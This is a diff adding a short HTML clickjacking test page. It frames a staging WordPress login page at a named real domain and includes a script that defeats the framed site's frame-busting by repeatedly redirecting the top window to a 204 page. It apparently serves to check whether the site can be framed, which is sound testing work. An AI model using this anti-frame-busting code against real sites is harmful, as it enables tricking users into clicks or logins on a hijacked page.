@@ -1,0 +1,23 @@
+<html>
+<head>
+<style>
+	html {
+	display: block;
+}
+</style>
+</head>
+<h1>If Page opens in this iframe it's vulnerable to ClickJacking...</h1>
+	<script>
+		var preventbust = 0;
+		window.onbeforeunload = function() {preventbust++}
+		setInterval(function() {
+			if(preventbust>0) {
+				preventbust=2;
+				window.top.location = "http://nocontent-204.html";
+			}
+		}, 1);
+	</script>
+<body>
+	<iframe src="https://staging.siriusxm.ca/wp-login.php" width=800 height=800></iframe>
+</body>
+</html>
